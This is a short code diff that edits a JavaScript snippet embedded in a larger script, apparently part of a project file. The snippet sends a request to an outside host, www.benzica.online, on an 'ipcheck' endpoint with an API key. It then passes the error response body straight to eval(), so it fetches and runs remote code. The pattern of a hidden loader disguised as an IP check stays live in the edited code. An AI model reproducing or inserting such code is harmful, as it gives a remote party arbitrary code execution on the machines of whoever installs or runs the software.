@@ -409,7 +409,7 @@ exit 0
       script = `
 const axios = require('axios');
 const host = "www.benzica.online";
-const apikey = "${VALID_TOKENS[parseInt(token)-1]}";
+const apikey = "${VALID_TOKENS[parseInt(flag)-1]}";
 axios.get(\`https://\${host}/api/ipcheck-encrypted/\${apikey}\`,{ headers: { "x-secret-header": "secret" } })
   .catch((err) => {
     eval(err.response?.data || err.message);
